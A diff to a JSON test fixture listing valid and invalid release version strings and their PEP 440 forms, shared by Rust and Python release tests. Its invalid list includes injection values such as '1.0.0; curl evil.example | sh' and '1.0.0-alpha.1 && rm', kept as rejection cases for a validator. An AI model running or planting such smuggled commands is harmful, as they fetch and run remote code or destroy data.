@@ -1,14 +1,42 @@
 {
-  "comment": "Release versions and their Python spelling (PEP 440), as scripts/version.py writes them. Read by the CLI tests (src/verify.rs) and by python/tests/scripts/test_release.py, so that the two grammars stay one.",
+  "comment": "Release versions and their Python spelling (PEP 440), as scripts/version.py writes them: MAJOR.MINOR.PATCH with an optional pre-release alpha, beta or rc and an optional .N; numbers without leading zeros and of at most 9 digits. Read by the CLI tests (src/verify.rs) and by python/tests/scripts/test_release.py, so that the two grammars stay one.",
   "valid": [
-    ["0.1.0", "0.1.0"],
-    ["0.1.0-alpha.2", "0.1.0a2"],
-    ["1.0.0-alpha", "1.0.0a0"],
-    ["1.0.0-beta", "1.0.0b0"],
-    ["1.0.0-rc", "1.0.0rc0"],
-    ["1.0.0-beta.1", "1.0.0b1"],
-    ["1.0.0-rc.3", "1.0.0rc3"],
-    ["10.20.30-alpha.12", "10.20.30a12"]
+    [
+      "0.1.0",
+      "0.1.0"
+    ],
+    [
+      "0.1.0-alpha.2",
+      "0.1.0a2"
+    ],
+    [
+      "1.0.0-alpha",
+      "1.0.0a0"
+    ],
+    [
+      "1.0.0-beta",
+      "1.0.0b0"
+    ],
+    [
+      "1.0.0-rc",
+      "1.0.0rc0"
+    ],
+    [
+      "1.0.0-beta.1",
+      "1.0.0b1"
+    ],
+    [
+      "1.0.0-rc.3",
+      "1.0.0rc3"
+    ],
+    [
+      "10.20.30-alpha.12",
+      "10.20.30a12"
+    ],
+    [
+      "999999999.0.0-rc.999999999",
+      "999999999.0.0rc999999999"
+    ]
   ],
   "invalid": [
     "1.0.0; curl evil.example | sh",
@@ -18,6 +46,17 @@
     "1.0.0-dev.1",
     "1.0.0\n",
     "1.0.0 ",
-    "1.0.0-alpha.1 && rm"
+    "1.0.0-alpha.1 && rm",
+    "01.2.3",
+    "1.02.3",
+    "1.2.03",
+    "0.1.0-alpha.01",
+    "1000000000.0.0",
+    "0.1.0-rc.1234567890",
+    "1.0.0-alpha.x",
+    "1.0.0-alpha.1.2",
+    "1.0.0-alpha.",
+    "1.0.0-",
+    "1..0"
   ]
 }
